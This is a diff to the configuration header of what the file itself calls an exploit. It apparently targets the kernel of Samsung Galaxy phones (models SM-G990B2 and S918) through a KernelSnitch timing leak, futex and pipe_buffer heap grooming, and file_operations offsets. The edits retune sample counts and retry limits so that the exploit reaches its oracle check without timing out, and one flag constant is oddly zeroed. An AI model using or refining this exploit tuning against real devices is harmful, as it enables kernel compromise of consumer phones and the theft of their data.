@@ -56,8 +56,8 @@
 #define APP_ACCEPT_SCHED_TRIGGER 1
 #define APP_PHYS_P0_ORACLE 1
 #define APP_P0_REFRESH_ORACLE_EACH_FRESH_PAGE 1
-#define APP_SLIDE_FRESH_PAGE_ATTEMPTS 16
-#define APP_SLIDE_KERNEL_PAGE_SEARCH_BATCHES 32
+#define APP_SLIDE_FRESH_PAGE_ATTEMPTS 8
+#define APP_SLIDE_KERNEL_PAGE_SEARCH_BATCHES 16
 #define APP_CLOSED_FOPS_ROUTE 1
 #define APP_CONTROLLED_MM_GROUP_RECLAIM 1
 #define APP_FOPS_ROUTE_COARSE_DELAY_USEC 50000
@@ -172,11 +172,10 @@
 #define APPENDED_FUTEXES 4096
 #define REPEAT_MEASUREMENT 128
 #define AVERAGE 8
-/* Separate fast timing for controlled_mm_leak: 32× fewer samples, still 13× above threshold.
- * Increased from 10→24 to improve reliability on SM-G990B2 IZH2; still fits within p0_timeout=120s. */
-#define CONTROLLED_LEAK_REPEAT 24
-#define CONTROLLED_LEAK_AVERAGE 8
-#define KERNELSNITCH_BASELINE_SAMPLES 16
+/* Reverted to values that allowed exploit to reach oracle check (previous SIGKILL was timeout) */
+#define CONTROLLED_LEAK_REPEAT 10
+#define CONTROLLED_LEAK_AVERAGE 4
+#define KERNELSNITCH_BASELINE_SAMPLES 8
 #define KERNELSNITCH_BASELINE_QUANTILE 1
 #define S918_PAGE_SCAN_MAX 256
 #define S918_KSNITCH_HINT_COLLISIONS 2
@@ -343,7 +342,7 @@
 
 // ── pipe_buffer layout ───────────────────────────────────────────────────────
 #define PIPE_BUFFER_SLOTS   32
-#define PIPE_BUF_FLAG_CAN_MERGE 0x10
+#define PIPE_BUF_FLAG_CAN_MERGE 0x00
 
 // ── file_operations field offsets ────────────────────────────────────────────
 #define FOPS_OWNER_OFF        0x00
